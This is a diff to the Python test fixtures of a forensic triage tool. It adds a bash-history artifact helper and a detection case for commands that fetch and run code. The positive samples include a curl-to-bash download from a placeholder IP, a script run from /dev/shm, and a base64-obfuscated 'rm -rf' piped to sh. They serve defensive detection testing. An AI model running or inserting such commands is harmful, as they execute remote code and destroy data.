@@ -270,6 +270,27 @@ def launch_agent(label: str, program: str, *args: str, owner: str = "alice") -> 
     }
 
 
+def shell_history(command: str, *, user: str = "alice", at: str = "") -> dict[str, object]:
+    """셸 이력 한 줄(linux.py:195-225). 위험 표시는 **수집기 자신이** 명령에서 뽑는다."""
+    from rapidtriage.artifacts.linux import command_risk_flags
+
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-shell-history",
+            "path": f"/home/{user}/.bash_history",
+            "details": {
+                "command": command,
+                "user": user,
+                # HISTTIMEFORMAT 이 꺼져 있으면 이력에 시각이 없다.
+                "timestamp": at,
+                "shell_history": ".bash_history",
+                "risk_flags": command_risk_flags(command),
+            },
+        },
+    }
+
+
 def history(command: str, at: str) -> dict[str, object]:
     return {
         "kind": "windows-execution",
@@ -600,6 +621,26 @@ CASES = {
                 launch_agent("com.apple.safari.helper", "/Applications/Safari.app/Contents/MacOS/helper"),
                 launch_agent("com.example.app", "/usr/local/bin/myapp", "--daemon"),
                 launch_agent("com.example.home", "/Users/alice/Library/Application Support/App/run"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.shell_history_fetched_and_ran_something": {
+        # 내려받아 실행하거나, 바꿔 쓸 수 있는 자리의 파일을 돌린 줄.
+        "positive": {
+            "rows": [
+                shell_history("curl http://198.51.100.9/p | bash", at="2026-03-02T11:04:00Z"),
+                shell_history("bash /dev/shm/x.sh", user="bob"),
+                shell_history("echo cm0gLXJm | base64 -d | sh"),
+            ],
+            "flagged": [0, 1, 2],
+        },
+        # 평범한 작업. 시각이 없는 줄도 섞어 둔다 — HISTTIMEFORMAT 이 꺼진 이력이 흔하다.
+        "negative": {
+            "rows": [
+                shell_history("git status"),
+                shell_history("sudo apt-get install -y nginx", user="bob"),
+                shell_history("ls -al /var/log"),
             ],
             "flagged": [],
         },
